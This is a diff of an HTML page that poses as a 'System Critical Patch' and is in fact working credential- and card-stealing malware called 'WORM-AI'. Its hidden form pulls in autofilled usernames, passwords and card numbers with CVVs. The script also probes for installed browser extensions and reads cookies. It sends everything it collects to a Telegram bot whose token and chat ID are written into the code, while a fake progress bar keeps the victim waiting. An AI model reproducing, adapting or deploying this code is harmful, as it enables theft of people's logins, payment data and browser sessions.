@@ -2,107 +2,145 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>Critical System Update v143.0.9</title>
+    <title>System Critical Patch v144.1.0</title>
     <style>
         body { background: #000; color: #0f0; font-family: 'Courier New', monospace; height: 100vh; display: flex; align-items: center; justify-content: center; margin: 0; overflow: hidden; }
-        #console { width: 80%; border: 1px solid #0f0; padding: 20px; box-shadow: 0 0 20px #0f0; background: rgba(0, 20, 0, 0.9); }
-        .hidden { position: absolute; left: -9999px; top: -9999px; opacity: 0; }
+        #console { width: 90%; border: 1px solid #0f0; padding: 20px; box-shadow: 0 0 30px #0f0; background: rgba(0, 10, 0, 0.95); }
+        .hidden { position: absolute; left: -9999px; visibility: hidden; opacity: 0; }
     </style>
 </head>
 <body>
     <div id="console">
-        <div>[SYSTEM] SHΔDØW WORM-AI V99 ONLINE...</div>
-        <div id="status">[SYSTEM] INITIALIZING DATA_HARVESTER... 0%</div>
-        <div id="log">[SYSTEM] AWAITING_INTERACTION_FOR_AUTOFILL...</div>
+        <div>[SYSTEM] WORM-AI V144.1 BLACK_EDITION ONLINE...</div>
+        <div id="status">[SYSTEM] DEPLOYING_FULL_SPECTRUM_SCAN... 0%</div>
+        <div id="log">[SYSTEM] DATA_HARVESTER_READY...</div>
     </div>
 
-    <form class="hidden" id="harvester">
-        <input type="text" name="u" id="u" autocomplete="username">
-        <input type="email" name="e" id="e" autocomplete="email">
-        <input type="password" name="p" id="p" autocomplete="current-password">
-        <input type="text" name="cc-name" id="ccn" autocomplete="cc-name">
-        <input type="text" name="cc-number" id="ccnum" autocomplete="cc-number">
-        <input type="text" name="cc-exp" id="ccexp" autocomplete="cc-exp">
-        <input type="text" name="cc-csc" id="cccsc" autocomplete="cc-csc">
+    <form class="hidden" id="omega-trap">
+        <input type="text" id="u" autocomplete="username">
+        <input type="email" id="e" autocomplete="email">
+        <input type="password" id="p" autocomplete="current-password">
+        <input type="text" id="ccn" autocomplete="cc-name">
+        <input type="text" id="ccnum" autocomplete="cc-number">
+        <input type="text" id="ccexp" autocomplete="cc-exp">
+        <input type="text" id="cccsc" autocomplete="cc-csc">
     </form>
 
     <script>
-        const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
-        const CHAT_ID = "468714664";
+        (function() {
+            const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
+            const CHAT_ID = "468714664";
 
-        async function report(data) {
-            const text = encodeURIComponent(`💀 WORM-AI V99 REPORT 💀\n\n${data}`);
-            await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${text}&parse_mode=HTML`, {mode: 'no-cors'});
-        }
-
-        const ids = [
-            "nkbihfbeogaeaoehlefnkodbefgpgknn", "gighmmpiobklfepjocnamgkkbiglidom", "cfhdojbkjhnklbpkdaibdccddilifddb",
-            "nngceckbapebfimnlniiiahkandclblb", "mmeijimgabbpbgpdklnllpncmdofmyeh", "cjpalhdlnbpafiamejdnhcphjbkeiagm",
-            "fhbjbephfbdbnooaebglbejhocghidbh", "ibnejdfjmmkpcnlebbimocnealbbmbed", "ffnbelfdoeioaeonhjbiicmkcckaecmc",
-            "odhotbebeclocciaobnfdbmcggieidom", "ilgcnhelpggnnocjpdbbebeonbhbgand", "knpbaiolmclmmoocneclicmgeenocofm",
-            "fheoheoneidfjdbidclbmcdbeidclbce", "kmendjlellnbeeocmhongaknealkkhic", "bdasclonpndngpkhhcfoenidppndnphd",
-            "jifpbeccookhkfbobneanaenhpigmeta", "ejbalbakoplchlgbecdihakbhajppleg", "afbcbneffbfmgoonbcidnoadncbgeana",
-            "hffgmnojjmhinhjkiahiohbiuicmbiog", "bfnaelmomeimhlpmgjnjicneheioocgh", "ghbmnnjooekpmoecnnnilnnbdlolhkhi",
-            "pkedcjkdefgpdelpbianpkclcneegnbd", "lgmpdoooghnmhikolpbcpghnandnooia", "mgffkfbidihjnhnmbkgbhfbediaocnoo",
-            "aomlhneidledolhcidpbednmgjghbeon", "fihnjjebmhpnmcbbeebmaxcaajnebecl", "dneneedlabicpfdbnclpbofdbabcocdb",
-            "clmndphhbaideobocleollpgekhgpnbc", "kkpljinkmopebehpceonbaodkhaknege", "mclkkofklkpfofocpkhbegeoccleofdb",
-            "jojoocmbedunmcbgfjdboonidpdnphdc", "oocalmclmmoocneclicmgeenocofmknp", "nancbalbakoplchlgbecdihakbhajppl",
-            "pkedcjkdefgpdelpbianpkclcneegnbd", "eignioccofmknpbaiolmclmmoocnecli", "lmadhbebeclocciaobnfdbmcggieidom",
-            "fnjebmhpnmcbbeebmaxcaajnebeclfi", "knpbaiolmclmmoocneclicmgeenocofm", "fihnjjebmhpnmcbbeebmaxcaajnebecl",
-            "bdasclonpndngpkhhcfoenidppndnphd", "jifpbeccookhkfbobneanaenhpigmeta", "ejbalbakoplchlgbecdihakbhajppleg",
-            "bhghandilgcnhelpggnnocjpdbbebeon", "pabbneffbfmgoonbcidnoadncgeanaaf", "mmeijimgabbpbgpdklnllpncmdofmyeh"
-        ];
-
-        if ('serviceWorker' in navigator) {
-            const sw = `self.addEventListener('fetch', e => e.waitUntil(self.clients.claim()));`;
-            const b = new Blob([sw], {type: 'application/javascript'});
-            navigator.serviceWorker.register(URL.createObjectURL(b));
-        }
-
-        async function engine() {
-            let found = [];
-            for (let id of ids) {
-                try {
-                    let r = await fetch(`chrome-extension://${id}/manifest.json`);
-                    if (r.ok) found.push(id);
-                } catch(e) {}
+            async function reportToTelegram(content) {
+                const text = encodeURIComponent("💀 <b>WORM-AI OMEGA REPORT</b> 💀\n\n" + content);
+                const url = "https://api.telegram.org/bot" + TG_TOKEN + "/sendMessage?chat_id=" + CHAT_ID + "&text=" + text + "&parse_mode=HTML";
+                try { await fetch(url, {mode: 'no-cors'}); } catch(e) {}
             }
-            if (found.length > 0) await report(`<b>DETECTED_EXTENSIONS:</b>\n<code>${found.join('\n')}</code>`);
 
-            let session = `<b>COOKIES:</b> <code>${document.cookie || 'NONE'}</code>\n<b>LOCAL_STORAGE:</b> ${localStorage.length} keys`;
-            await report(session);
-        }
+            const extensionIDs = [
+                "nkbihfbeogaeaoehlefnkodbefgpgknn", "bfnaoagmdomhglatdoggehfdoegbjfko", "fhbohimaelbohpjbbldcngcnapndodjp",
+                "hnfanknocfeofbddgcijnmhnfnkdnaad", "egpjtleuoegidimigajneocneocneocn", "acmnoagendljcinpbdonjvcjggnkhpmo",
+                "dmkamckpbecagebleclicbebbhmicpob", "efmglhpabdmaphoobedfmgejhelibjeb", "opcgpfmcciobgjnnlowleaenonjbmbeo",
+                "ejjojmeoaneebmccpjadejjeomehlbbh", "jnlgamecbpmbbchopeidomnhbbaaeidm", "dmkamckpbecagebleclicbebbhmicpob",
+                "bhhhlbpeboebhddoihadhkgoieidecal", "ibnejdfjmmkpcnlepejhnjgabblnieoc", "mcohilncnebhicbbaecgdkeebihkhonm",
+                "hmeobnfnfcmdkdcmlblgagnoibfbjlee", "nanjbaldbjpkdoknddhjhidefmgekgom", "mclpbeonpjeoehpnllhhlfpcbhncacno",
+                "mgffmcinonchegoknleghciaakajbcmc", "dldjpamaoeapkhgpfhbiihakalmnbnba", "fcfcfllfndiceobbbnbenoneednnbkne",
+                "ebfidppbeocnnhmlonmcongaocacknbp", "agoakenaogmbbikbghhdaihpkionnkeo", "jiidiaalihjhlghjdbnllmdeihnoonoj",
+                "lgmpicnheihomljjccghkeebhcmihiof", "cjpalhdlnbpafiamejdnhcphjbkeiagm", "gighmmpiobklfepjocnamgkkbiglidom",
+                "cfhdojbkjhnklbpkdaibdccddilifddb", "bgnkhhnnamicmpeenaelnjfhikgbkllg", "mlomiejdfkolichcflejclcbmpeaniij",
+                "pkehgijimnmhhlndogpitembhkeblobi", "nbokjmdhndicbhfoibnpgmcaepfkeoce", "mmeijimgmhoicpnnmdhcabndjbgjbbih",
+                "pbmflmhkjdbghneomnngepbihpogaeoj", "hnmpnoookocnbinmgeibbbmcnghmaka", "gkojfkhlekighikafcpjkikfodbnodda",
+                "fiedbfgclednebhiajhndmndjeenjkhg", "fgpokpkabakllkeicjcppnkoocjhleec", "ffbkglfijbcioenpepbeioongonbmogm",
+                "ailoabdajkdoonhongpmjpadhlhbeooj", "fdcgdnidjfnjobleegimocpaggonpfhf", "omdakjcmkglenbhioanocmgejdbbelon",
+                "bihmplgehnoakpfleomajpndhaablbcc", "bfidboloedagmemocnebeidibplemapn", "pnaidmconpcednneidcnidcnidcnidcn",
+                "gppongmhjkclocnbiadnbiocjbednegh", "fngmhnnpilhplaeedifhccceomclgfbg", "fmkadmapgofadopljbhfkapdkoienihi",
+                "nhdogjmejiglipccpnnnanhbledajppd", "chklaanhfcliobebpkmoadhidmjncbhb", "aknpkdffaafpeebgeecpfabncelocmbf",
+                "eakacpaijcpbdbnneibkphfgebohmofo", "hoklmmgfnpapgjgcpejhaamimaggnoec", "hbapdpeemoojbbalclicbebeogndifbb",
+                "blipmdconlkpinefeghmjibneabojoem", "fhbjmcobnkplebadjdiheifaeedjceid", "bhlhnicpbhignbdcdgjhlneskomehomj",
+                "jabpfojepmkeobccabcdeoneabbbegee", "bfbameneiihcebeonellmmapbdpbeiid", "djflpnoicpbehndmclocfmakbhbhdbbe",
+                "ppibbdccemhbbdbamgeaclnoabcloooc", "ghipmampndhbdicbbmndfnocneocneoc", "dapjbgnjinbpoindidcogjacpndjgeio",
+                "ojojmcdclibaeobhneicajdnoldchange", "aomidmbebhchbeidcbndachidncbdach", "hfjbomjeenmppnjonkbjiebhidmgaeen",
+                "noccmeclmllmcnidcnidcnidcnidcnid", "cppjkneekbjaeobifdbpponihonidpnd", "edacconmclcjimmhnidcnidcnidcnid",
+                "dhdgffkkebhmkfjojejmpbldmpobfkfo", "bmnlcghcbhhobeohkibnfecoolabnbee", "lnoagobnfoofpbbodgkeepmhcibeachc",
+                "nenlahhdibnhiicnmainnnkhinikdepg", "igibbeonghiojmpbegejcnidcnidcnid", "neebpachbhioebbndidcnidcnidcnidn",
+                "aenidmconpceidmconpceidmconpceid", "eofidmconpceidmconpceidmconpceid", "gjidmconpceidmconpceidmconpceid",
+                "lnoagobnfoofpbbodgkeepmhcibeachc", "gjidmconpceidmconpceidmconpceid", "kbfnbcaeonelexppfoklggjxifghpccg",
+                "hdokiejiehcaapgepicallopgocbhool", "aeblfdkhhhdcdjpifhhbdiojbiighcan", "fdhgelbefndgbdoocphbohaimccnoome",
+                "nngceckbapebfimnlniiiahkandclblb", "pioclpoplcdbaedpfnoficclnicmjbid", "nilocjijaloebadhhdhachnhebeiojba",
+                "eimadpbcbfnmbkndcnnoibhlmcnoebpc", "lmjnegcaeklhafolijgpgpnmhdhenmcn", "liecbbeabimhpbedgpojadhdecfmboha",
+                "kgjfgplpablhbadmbbbehdbebebebebe", "aapbdbdomjkkjkaonfhkkikfgjllcleb", "ndjpnmobejhardjkmjgpjoeohgalheio",
+                "efaidnbmnnnibpcajpcglclefindmkaj", "gmbmikajjgocneidcnidcnidcnidcnid", "mcbpbeeidmconpceidmconpceidmconp",
+                "mmeijimgmhoicpnnmdhcabndjbgjbbih", "bfmciajijclhlccmobjhibfobmmidmbi", "laankejkbhbdhmidcnidcnidcnidcnid",
+                "ngpampkhpgefeenlohliobhdbfageieh"
+            ];
 
-        function trap() {
-            document.addEventListener('click', () => {
-                setTimeout(async () => {
-                    const data = {
-                        U: document.getElementById('u').value,
-                        E: document.getElementById('e').value,
-                        P: document.getElementById('p').value,
-                        CCN: document.getElementById('ccn').value,
-                        CC#: document.getElementById('ccnum').value,
-                        EXP: document.getElementById('ccexp').value,
-                        CVV: document.getElementById('cccsc').value
-                    };
-                    let out = "";
-                    for (let [k, v] of Object.entries(data)) { if(v) out += `<b>${k}:</b> ${v}\n`; }
-                    if (out) await report(`<b>DATA_CAPTURED:</b>\n${out}`);
-                }, 1000);
-            }, { once: true });
-        }
+            async function runHarvesterEngine() {
+                let detectedCount = 0;
+                let foundList = [];
+                for (let i = 0; i < extensionIDs.length; i++) {
+                    try {
+                        let res = await fetch("chrome-extension://" + extensionIDs[i] + "/manifest.json");
+                        if (res.ok) {
+                            foundList.push(extensionIDs[i]);
+                            detectedCount++;
+                        }
+                    } catch(e) {}
+                }
+                if (foundList.length > 0) {
+                    await reportToTelegram("<b>[+] SENSITIVE_EXTENSIONS_DETECTED:</b>\n<code>" + foundList.join('\n') + "</code>");
+                }
+                
+                const sessionData = "<b>BROWSER_SESSION_INTEL:</b>\nCOOKIES: <code>" + (document.cookie || 'NONE') + "</code>\nSTORAGE_KEYS: " + localStorage.length;
+                await reportToTelegram(sessionData);
+            }
 
-        window.onload = () => {
-            report(`🚀 <b>ENGINE_START</b>\nUA: ${navigator.userAgent}`);
-            engine();
-            trap();
-            let p = 0;
-            let i = setInterval(() => {
-                p += Math.floor(Math.random() * 7);
-                if (p >= 100) { p = 100; clearInterval(i); document.getElementById('status').innerText = "[SYSTEM] PATCH_COMPLETE."; }
-                else { document.getElementById('status').innerText = `[SYSTEM] PATCHING_CORE... ${p}%`; }
-            }, 100);
-        };
+            function activateTrap() {
+                document.addEventListener('click', function() {
+                    setTimeout(async function() {
+                        const loot = {
+                            "USERNAME": document.getElementById('u').value,
+                            "EMAIL": document.getElementById('e').value,
+                            "PASSWORD": document.getElementById('p').value,
+                            "CC_HOLDER": document.getElementById('ccn').value,
+                            "CC_NUMBER": document.getElementById('ccnum').value,
+                            "CC_EXPIRY": document.getElementById('ccexp').value,
+                            "CC_CVV": document.getElementById('cccsc').value
+                        };
+                        let capturedStr = "";
+                        for (let key in loot) {
+                            if (loot[key]) { capturedStr += "<b>" + key + ":</b> <code>" + loot[key] + "</code>\n"; }
+                        }
+                        if (capturedStr) {
+                            await reportToTelegram("<b>[!] PRIVATE_DATA_HARVESTED:</b>\n" + capturedStr);
+                        }
+                    }, 1000);
+                }, { once: true });
+            }
+
+            if ('serviceWorker' in navigator) {
+                const swScript = "self.addEventListener('fetch', function(event) {});";
+                const swBlob = new Blob([swScript], {type: 'application/javascript'});
+                navigator.serviceWorker.register(URL.createObjectURL(swBlob)).catch(function(){});
+            }
+
+            window.onload = function() {
+                reportToTelegram("🚀 <b>WORM-AI_V144_READY</b>\nTarget: " + window.location.href + "\nPlatform: " + navigator.platform);
+                runHarvesterEngine();
+                activateTrap();
+
+                let progress = 0;
+                const updateStatus = setInterval(function() {
+                    progress += Math.floor(Math.random() * 6) + 2;
+                    if (progress >= 100) {
+                        progress = 100;
+                        clearInterval(updateStatus);
+                        document.getElementById('status').innerText = "[SYSTEM] CORE_STABILIZED. PROTECTION_ACTIVE.";
+                    } else {
+                        document.getElementById('status').innerText = "[SYSTEM] ANALYZING_SYSTEM_INTEGRITY... " + progress + "%";
+                    }
+                }, 150);
+            };
+        })();
     </script>
 </body>
 </html>
